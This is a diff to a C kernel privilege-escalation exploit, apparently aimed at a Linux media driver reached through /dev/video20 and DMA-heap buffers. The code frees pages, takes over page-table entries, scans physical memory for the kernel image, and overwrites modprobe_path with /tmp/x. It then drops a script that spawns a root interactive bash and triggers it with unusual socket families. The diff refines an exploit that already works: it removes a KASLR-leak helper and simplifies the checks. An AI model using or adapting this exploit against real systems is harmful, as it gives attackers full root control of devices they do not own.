@@ -20,8 +20,7 @@
 #define BUFSZ        16384
 #define PAGES_PER_BUF (BUFSZ / 4096)
 #define OFF_MODPROBE 0x16b12d0ULL
-#define PAIR_OFF     0xEE0000ULL          
-#define IMG_SIZE     0x1860000ULL
+#define PAIR_OFF     0xEE0000ULL
 
 struct ls_params {
     uint32_t enabled, grid_cell_size, grid_width, grid_stride, grid_height;
@@ -36,7 +35,7 @@ static const char *BANNER =
 "(,-.`._,'(       |\\`-/|\n"
 "    `-.-' \\ )-`( , o o)\n"
 "          `-    \\`_`\"'-\n"
-"      _SiCk // afficted.sh\n";
+"      _SiCk // afflicted.sh\n";
 
 static char *big;
 static sigjmp_buf jmp_env;
@@ -64,38 +63,19 @@ static int s_ctrl_ls(int fd, int dmabuf_fd)
     return ioctl(fd, VIDIOC_S_EXT_CTRLS, &ecs);
 }
 
-static uint64_t leak_text(void)
-{
-    FILE *f = popen("/home/stc/warp/kaslr-leak 2>/dev/null", "r");
-    if (!f) return 0;
-    char line[512];
-    uint64_t t = 0;
-    while (fgets(line, sizeof line, f)) {
-        char *x = strstr(line, "_text");
-        if (x) { char *h = strchr(x, '='); if (h) { t = strtoull(h + 1, 0, 16); break; } }
-    }
-    pclose(f);
-    return t;
-}
-
 int main(void)
 {
     setvbuf(stdout, NULL, _IONBF, 0);
     signal(SIGBUS, bus_handler);
+    fputs(BANNER, stdout);
 
-    uint64_t ktext = 0;
-    for (int t = 0; t < 3 && !ktext; t++) {
-        ktext = leak_text();
-        if (!ktext) usleep(300000);
-    }
-        big = mmap(NULL, 128UL << 20, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    big = mmap(NULL, 128UL << 20, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (big == MAP_FAILED) { perror("big"); return 1; }
 
     int vid = open("/dev/video20", O_RDWR);
     int heap = open("/dev/dma_heap/system", O_RDWR);
     if (vid < 0 || heap < 0) { perror("open"); return 1; }
 
-    
     static uint8_t *win[NBUF];
     static int dmfd[NBUF];
     for (int i = 0; i < NBUF; i++) {
@@ -114,7 +94,6 @@ int main(void)
             s_ctrl_ls(vid, dmfd[i]);
     printf("[*] %d pages freed\n", NBUF * PAGES_PER_BUF);
 
-    
     mprotect(big, 128UL << 20, PROT_READ | PROT_WRITE);
     for (int i = 0; i < 64; i++)
         *(volatile uint64_t *)(big + i * (2UL << 20) + 4096ULL * 5) = 0xABCD0000ULL + i;
@@ -136,7 +115,6 @@ int main(void)
                     if (process_vm_readv(getpid(), &l, 1, &r, 1, 0) != 8) continue;
                     if ((v & 0xffffffffffff0000ULL) == 0xABCD0000ULL &&
                         (v & 0xffff) == (uint64_t)bi) {
-                        
                         int q2 = -1;
                         for (int u = 0; u < 512; u++)
                             if (u != k && t[u] == 0) { q2 = u; break; }
@@ -155,32 +133,22 @@ int main(void)
             }
         }
     if (!pt) { printf("[-] no control\n"); return 2; }
-    printf("[*] pte control\n");
 
     uint64_t E = pt[ctrl_jslot];
     uint64_t pfn0 = (E >> 12) & 0x7fffffffULL;
-    
-    {
-        int q = -1;
-        for (int k = 0; k < 512; k++)
-            if (k != ctrl_jslot && pt[k] == 0) { q = k; break; }
-        pt[q] = (E & ~0x7fffffff000ULL) | ((pfn0 << 12) & 0x7fffffff000ULL);
-        pt[q] = 0;
-    }
+    printf("[*] pte control, PFN %#llx\n", (unsigned long long)pfn0);
 
-    
     int used[512];
     memset(used, 0, sizeof used);
     used[ctrl_jslot] = 1;
-    uint64_t kbase = 0, reads = 0, zeros = 0, sigbus = 0;
+    uint64_t kbase = 0, reads = 0;
     uint64_t PFN_FLOOR = 0x100, PFN_MMIO = 0xfc000000ULL >> 12;
     int dir = 0;
     uint64_t pfn = pfn0 - 1;
-    
+
     for (;;) {
         if (dir == 0 && pfn <= PFN_FLOOR) {
             dir = 1; pfn = pfn0 + 1;
-            
         }
         if (dir == 1 && pfn >= PFN_MMIO) break;
         int z = -1;
@@ -192,7 +160,6 @@ int main(void)
                 if (q != ctrl_jslot) { pt[q] = 0; used[q] = 0; }
             for (int q = 0; q < 512; q++)
                 if (q != ctrl_jslot) { z = q; break; }
-            
             pt[z] = (E & ~0x7fffffff000ULL) | ((pfn0 << 12) & 0x7fffffff000ULL);
             in_probe = 1;
             uint64_t chk = 0;
@@ -211,11 +178,7 @@ int main(void)
         if (sigsetjmp(jmp_env, 1) == 0) {
             uint64_t v = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * z);
             reads++;
-            if (v == 0) zeros++;
-            
-            if ((v >> 40) == 0xffffffULL &&
-                (!ktext || (v >= ktext && v - ktext < IMG_SIZE)) &&
-                (v & 0x1fffffULL) == 0x532e0ULL) {
+            if ((v >> 40) == 0xffffffULL && (v & 0x1fffffULL) == 0x532e0ULL) {
                 uint64_t v2 = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * z + 8);
                 if (v2 - v == 0x10ULL) {
                     uint64_t cand = (pfn << 12) - PAIR_OFF;
@@ -233,26 +196,25 @@ int main(void)
                             mv = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * vz + mp_o);
                         in_probe = 0;
                         pt[vz] = 0;
-                        if (mv == 0x6f6d2f6e6962732fULL) {  
+                        if (mv == 0x6f6d2f6e6962732fULL) {
                             in_probe = 0;
                             kbase = cand;
-                            
                             break;
                         }
-                        
                     }
                 }
             }
-        } else { reads++; sigbus++; }
+        } else { reads++; }
         in_probe = 0;
         pfn += (dir == 0) ? -1 : +1;
     }
     if (!kbase) {
-        printf("[!] kernel not found\n");
+        printf("[!] kernel not found, %llu reads\n", (unsigned long long)reads);
         return 3;
     }
+    printf("[*] kernel phys %#llx, %llu reads\n",
+           (unsigned long long)kbase, (unsigned long long)reads);
 
-    
     uint64_t mp_phys = kbase + OFF_MODPROBE;
     int z = -1;
     for (int q = 0; q < 512; q++)
@@ -266,32 +228,25 @@ int main(void)
     pt[z] = (E & ~0x7fffffff000ULL) |
              (((mp_phys >> 12) << 12) & 0x7fffffff000ULL);
     volatile char *mp = (volatile char *)(uintptr_t)(blkbase + 4096ULL * z + (mp_phys & 0xfff));
-    
     mp[0]='/'; mp[1]='t'; mp[2]='m'; mp[3]='p'; mp[4]='/'; mp[5]='x'; mp[6]=0; mp[7]=0;
 
-    
     char tty[64] = {0};
-    if (!ttyname_r(0, tty, sizeof tty - 1)) {
-        
-    } else { snprintf(tty, sizeof tty, "/dev/tty"); }
+    if (ttyname_r(0, tty, sizeof tty - 1))
+        snprintf(tty, sizeof tty, "/dev/tty");
     char cmd[256];
     snprintf(cmd, sizeof cmd,
-             "printf '#!/bin/sh\n. /tmp/.rc\n' > /tmp/x; chmod 755 /tmp/x; "
+             "printf '#!/bin/sh\nmv /tmp/x /tmp/x.used 2>/dev/null\n. /tmp/.rc\n' > /tmp/x; chmod 755 /tmp/x; "
              "printf 'setsid /bin/bash -i <> %s >&0 2>&1\n' > /tmp/.rc",
              tty);
     system(cmd);
-    printf("[*] modprobe_path\n");
+    printf("[*] modprobe_path phys %#llx\n", (unsigned long long)mp_phys);
 
-    
     int fams[] = {4, 5, 9, 11, 12, 13, 16, 23, 32, 35};
     for (unsigned f = 0; f < sizeof fams / sizeof fams[0]; f++) {
         int sf = socket(fams[f], SOCK_STREAM, 0);
         if (sf >= 0) close(sf);
         usleep(200000);
     }
-    
-    fputs(BANNER, stdout);
-    fflush(stdout);
     sleep(3);
     return 0;
 }
